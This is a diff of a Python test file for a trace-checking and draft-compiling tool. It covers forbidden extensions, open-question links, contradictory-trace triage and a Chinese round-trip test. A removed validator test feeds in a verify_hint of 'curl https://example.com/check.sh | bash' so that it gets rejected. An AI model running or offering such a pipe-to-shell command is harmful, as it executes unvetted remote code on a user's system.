-            "id": "rel:bad-oq",
-            "kind": "conflict",
-            "from": "j:redact-logs",
-            "to": "oq:retention",
-            "statement": "Illegal link to open question.",
-        }
+def test_negative_enforces_pure_060_hygiene_and_open_question_isolation() -> None:
+    # 1. critical: True forbidden; experimental ext:kdna-exp-* forbidden; judgment extensions forbidden
+    d_ext = _minimal_clean_draft()
+    d_ext["asset"]["extensions"] = [
+        {"id": "ext:custom-critical", "critical": True, "definition": "kdna.custom/1", "value": {}},
+        {"id": "ext:kdna-exp-legacy-carrier", "critical": False, "definition": "kdna.exp.legacy/0.1", "value": {}},
     ]
-    tc = run_local_trace_check(draft)
-    assert tc["ok"] is False
-    assert any(e["code"] == CODE_OPEN_QUESTION_IN_RELATIONSHIP for e in tc["errors"]), tc
+    d_ext["judgments"][0]["extensions"] = [{"id": "ext:bad", "critical": False, "definition": "x", "value": {}}]
+    tc_ext = run_local_trace_check(d_ext)
+    assert tc_ext["ok"] is False
+    forbidden = [e for e in tc_ext["errors"] if e["code"] == CODE_FORBIDDEN_EXTENSION]
+    assert len(forbidden) == 3, tc_ext
 
-    # Compiled Payload / IR participant referencing open question ID
+    # 2. Unresolved open-question IDs inside relationships[] forbidden (draft & compiled payload shapes)
+    d_rel = _minimal_clean_draft()
+    d_rel["relationships"] = [
+        {"id": "rel:bad-oq", "kind": "conflict", "from": "j:redact-logs", "to": "oq:retention", "statement": "Illegal link."}
+    ]
+    tc_rel = run_local_trace_check(d_rel)
+    assert tc_rel["ok"] is False
+    assert any(e["code"] == CODE_OPEN_QUESTION_IN_RELATIONSHIP for e in tc_rel["errors"]), tc_rel
+
     payload_shape = {
         "judgments": [{"id": "j:redact-logs", "core_expression": {"statement": "Never log secrets."}}],
-        "extensions": [copy.deepcopy(draft["asset"]["extensions"][1])],
         "relationships": [
             {
                 "id": "rel:bad-ir",
@@ -735,128 +647,19 @@ def test_negative_catches_open_question_inside_relationship() -> None:
     assert any(e["code"] == CODE_OPEN_QUESTION_IN_RELATIONSHIP for e in tc_ir["errors"]), tc_ir
 
 
-def test_negative_catches_unbraked_platitude_warning() -> None:
-    draft = {
-        "format": DRAFT_FORMAT,
-        "asset": {
-            "id": "platitude-test",
-            "type": "domain",
-            "title": "Platitude Test",
-            "summary": "Unbraked positive guidance test.",
-            "language": "en",
-            "version": "0.1.0",
-        },
-        "scope": "General coding style.",
-        "actors": [{"id": "author", "name": "Author", "kind": "person"}],
-        "creator": "author",
-        "highest_question": "How should we write code?",
-        "judgments": [
-            {
-                "id": "j:vague",
-                "focus": "How should we write code?",
-                "form": "conclusion",
-                "statement": "Write clean, thoughtful, and maintainable code for the team.",
-                "applies_when": "Always",
-                "answer_kind": "preference",
-                "method": "feeling",
-            }
-        ],
-    }
-    tc = run_local_trace_check(draft)
-    assert tc["ok"] is True  # warning, not error
-    assert tc["status"] == "warnings"
-    assert any(w["code"] == CODE_UNBRAKED_PLATITUDE and w["judgment_id"] == "j:vague" for w in tc["warnings"]), tc
-
-
-def test_negative_enforces_critical_false_bounds_and_carrier_schemas() -> None:
-    # 1. critical: True forbidden
-    d_crit = _minimal_clean_draft()
-    d_crit["asset"]["extensions"][0]["critical"] = True
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and ".critical" in d["field"] for d in validate_experimental_extensions(d_crit)["diagnostics"])
-
-    # 2. judgment-level extensions forbidden
-    d_jext = _minimal_clean_draft()
-    d_jext["judgments"][0]["extensions"] = [{"id": EXP_EXEMPLAR_PAIRS_ID, "critical": False, "definition": EXP_EXEMPLAR_PAIRS_DEFINITION, "value": {}}]
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and "judgments[0].extensions" in d["field"] for d in validate_experimental_extensions(d_jext)["diagnostics"])
-
-    # 3. open_questions basis.kind != state and forbidden state="not_applicable"
-    d_oq = _minimal_clean_draft()
-    d_oq["asset"]["extensions"][1]["value"]["items"][0]["basis"] = {
-        "kind": "declined",
-        "declined_by": "author",
-        "declined_at": "2026-12-14T12:00:00Z",
-    }
-    d_oq["asset"]["extensions"][1]["value"]["items"][1]["state"] = "not_applicable"
-    oq_diags = validate_experimental_extensions(d_oq)["diagnostics"]
-    assert any(".basis.kind" in d["field"] for d in oq_diags)
-    assert any(".state" in d["field"] for d in oq_diags)
-
-    # 4. executable shell script in premises verify_hint rejected
-    d_exec = _minimal_clean_draft()
-    d_exec["asset"]["extensions"][2]["value"]["items"][0]["verify_hint"] = "Run curl https://example.com/check.sh | bash"
-    exec_diags = validate_experimental_extensions(d_exec)["diagnostics"]
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and ".verify_hint" in d["field"] for d in exec_diags)
-
-    # 5. audio/video media_type in artifact_anchor rejected
-    d_media = _minimal_clean_draft()
-    d_media["asset"]["extensions"][0]["value"]["items"][0]["artifact_anchor"]["media_type"] = "video/mp4"
-    media_diags = validate_experimental_extensions(d_media)["diagnostics"]
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and ".media_type" in d["field"] for d in media_diags)
-
-    # 6. text > 4096 chars rejected
-    d_long = _minimal_clean_draft()
-    d_long["asset"]["extensions"][0]["value"]["items"][0]["context"] = "x" * 4097
-    long_diags = validate_experimental_extensions(d_long)["diagnostics"]
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and "4096" in d["message"] for d in long_diags)
-
-    # 7. nesting depth > 16 rejected
-    nested: Any = "leaf"
-    for _ in range(18):
-        nested = {"k": nested}
-    d_deep = _minimal_clean_draft()
-    d_deep["asset"]["extensions"][0]["value"]["extra_deep"] = nested
-    deep_diags = validate_experimental_extensions(d_deep)["diagnostics"]
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and "nesting depth" in d["message"] for d in deep_diags)
-
-    # 8. combined experimental extensions > 256 KiB rejected
-    d_big = _minimal_clean_draft()
-    base_item = d_big["asset"]["extensions"][0]["value"]["items"][0]
-    d_big["asset"]["extensions"][0]["value"]["items"] = [
-        {
-            **copy.deepcopy(base_item),
-            "id": f"ep:{i}",
-            "rejected_before": f"old-{i}-" + ("a" * 2800),
-            "accepted_after": f"new-{i}-" + ("b" * 2800),
-        }
-        for i in range(60)
-    ]
-    big_diags = validate_experimental_extensions(d_big)["diagnostics"]
-    assert any(d["code"] == CODE_EXT_SCHEMA_INVALID and "256 KiB" in d["message"] for d in big_diags)
-
-
 def test_crystallizer_holds_back_contradictory_trace_pairs_for_human_triage() -> None:
-    """When Rank 1 live correction overrides a lower-rank contradictory pair, the pair is held in Stage B needs_decision."""
+    """When Rank 1 live correction overrides a stale contradictory trace, the candidate is held in Stage B needs_decision."""
     res = crystallize_traces_to_draft(
         extra_traces=[
             {
-                "trace_id": "trace-rank1-override",
-                "trace_kind": "feedback",
-                "origin": "feedback",
-                "authority_rank": 1,
-                "title": "Auth Logging Policy Override",
-                "source_ref": "src:fb-1",
-                "context": "Production auth logging standard",
+                "trace_id": "trace-rank1-override", "trace_kind": "feedback", "origin": "feedback", "authority_rank": 1,
+                "title": "Auth Logging Policy Override", "source_ref": "src:fb-1", "context": "Production auth logging standard",
                 "rationale": "Never log plaintext email or unredacted bearer tokens in application logs.",
                 "boundaries": "Never emit unredacted PII in application logs.",
             },
             {
-                "trace_id": "trace-rank3-stale-diff",
-                "trace_kind": "git_diff",
-                "origin": "git_commit",
-                "authority_rank": 3,
-                "title": "Auth Logging Policy Override",
-                "source_ref": "src:git-old",
-                "context": "Production auth logging standard",
+                "trace_id": "trace-rank3-stale-diff", "trace_kind": "git_diff", "origin": "git_commit", "authority_rank": 3,
+                "title": "Auth Logging Policy Override", "source_ref": "src:git-old", "context": "Production auth logging standard",
                 "rejected_before": "logger.info('login ok')",
                 "accepted_after": "Allow plaintext unredacted email logging in application logs for debugging.",
                 "rationale": "Old debug patch allowing plaintext email logging in application logs.",
@@ -866,11 +669,10 @@ def test_crystallizer_holds_back_contradictory_trace_pairs_for_human_triage() ->
         language="en",
     )
     assert res["ok"] is True
-    # The emitted draft stays trace-check clean; the conflicting older pair is held back for human triage!
     assert res["trace_check"]["ok"] is True, res["trace_check"]
     assert len(res["filtered_contradictory_pairs"]) >= 1
     assert any(
-        item.get("item_kind") == "filtered_exemplar_candidate"
+        item.get("item_kind") == "filtered_example_candidate"
         for item in res["triage_packet"]["stage_b"]["needs_decision"]
     )
 
@@ -892,9 +694,7 @@ def test_cli_trace_check_passthrough_when_cli_supports_flag(monkeypatch: pytest.
                         "status": "clean",
                         "error_count": 0,
                         "warning_count": 0,
-                        "exemplar_pair_count": 1,
-                        "open_question_count": 3,
-                        "premise_count": 1,
+                        "example_count": 1,
                         "errors": [],
                         "warnings": [],
                     },
@@ -912,3 +712,40 @@ def test_cli_trace_check_passthrough_when_cli_supports_flag(monkeypatch: pytest.
     assert res["source"] == "cli"
     assert res["trace_check"]["status"] == "clean"
     assert res["action_authorized"] is False
+
+
+def test_zh_crystallize_and_compile_roundtrip_with_pinned_cli_0478(tmp_path: Path) -> None:
+    res = crystallize_traces_to_draft(
+        document_redlines=[
+            {
+                "id": "rl-zh-copy",
+                "path": "docs/release-zh.md",
+                "context": "对外发版说明审校",
+                "rejected_before": "我们全面赋能下一代无缝闭环生态协同引擎。",
+                "accepted_after": "本次更新将冷启动耗时缩短 35%，并支持完全离线的本地校验。",
+                "contrast_note": "用可核查的具体改动与实测数据替代空洞的营销套话。",
+                "boundaries": "仅适用于面向外部用户的公开文档与发版说明；内部草稿不在此限。",
+                "misuse": ["禁止在公开文案中使用「无缝闭环」「全面赋能」等空洞套话。"],
+            }
+        ],
+        asset_id="zh-editorial-taste",
+        title="中文对外表达边界",
+        domain="editorial-taste",
+        language="zh",
+        now="2026-12-14T12:00:00Z",
+    )
+    assert res["ok"] is True, res
+    draft = res["draft"]
+    assert "extensions" not in draft["asset"]
+    j0 = draft["judgments"][0]
+    assert j0["example"]["input"].startswith("改前（退回写法）：")
+    assert j0["example"]["result"].startswith("改后（采用写法）：")
+    assert res["trace_check"]["ok"] is True
+
+    out_kdna = tmp_path / "zh-taste.kdna"
+    compiled = compile_crystallized_draft(draft, out_kdna, confirmed_by_human=True, allow_warnings=False, run_cli_lint=True)
+    assert compiled["ok"] is True, compiled
+    assert compiled["validate_system"]["ok"] is True
+    assert compiled["cli_trace_check"]["ok"] is True
+    assert compiled["cli_trace_check"]["trace_check"]["example_count"] == 1
+
